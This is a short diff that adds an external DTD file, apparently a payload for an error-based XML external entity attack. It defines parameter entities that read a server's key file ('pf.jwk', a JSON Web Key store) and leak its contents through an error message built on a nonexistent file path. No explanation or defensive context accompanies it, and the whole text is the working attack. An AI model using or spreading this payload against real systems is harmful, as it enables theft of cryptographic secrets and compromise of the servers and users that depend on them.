@@ -1,0 +1,4 @@
+<!ENTITY % file SYSTEM "file:///opt/out/instance/server/default/data/pf.jwk">
+<!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///NONEXISTENT_NEWDOMNODE/%file;'>">
+%eval;
+%error;
